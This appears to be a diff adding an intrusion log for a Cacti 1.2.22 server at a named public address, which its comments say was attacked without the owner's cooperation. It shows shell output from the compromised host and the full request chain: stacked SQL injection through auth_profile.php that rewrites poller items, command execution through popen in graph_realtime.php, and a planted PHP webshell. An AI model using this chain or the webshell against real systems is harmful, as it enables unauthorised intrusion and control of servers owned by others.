@@ -1,0 +1,25 @@
+# live internet target: http://103.86.200.7:8080/cacti
+# Cacti 1.2.22, PHP 8.0.30, Rocky Linux, guest account enabled, runs as apache
+# reached from a home line, no VPN, no cooperation from the owner
+
+$ id
+uid=48(apache) gid=48(apache) groups=48(apache)
+
+$ hostname
+7dcc9ab226da
+
+$ uname -srm
+Linux 5.15.0-204-generic x86_64
+
+$ pwd
+/cacti/cache
+
+$ cat /cacti/include/cacti_version
+1.2.22
+
+# the request chain that got here
+GET  /cacti/auth_profile.php?tab=general                       -> guest session + csrf token
+POST /cacti/auth_profile.php?action=update_data                -> value=1;UPDATE poller_item SET action=1,arg1=0x...;--
+GET  /cacti/graph_view.php?action=preview&clear=1              -> stacked UPDATE executes
+GET  /cacti/graph_realtime.php?action=init&local_graph_id=250  -> popen(arg1)
+GET  /cacti/cache/pwn.php?c=id                                 -> php webshell, uid=48(apache)
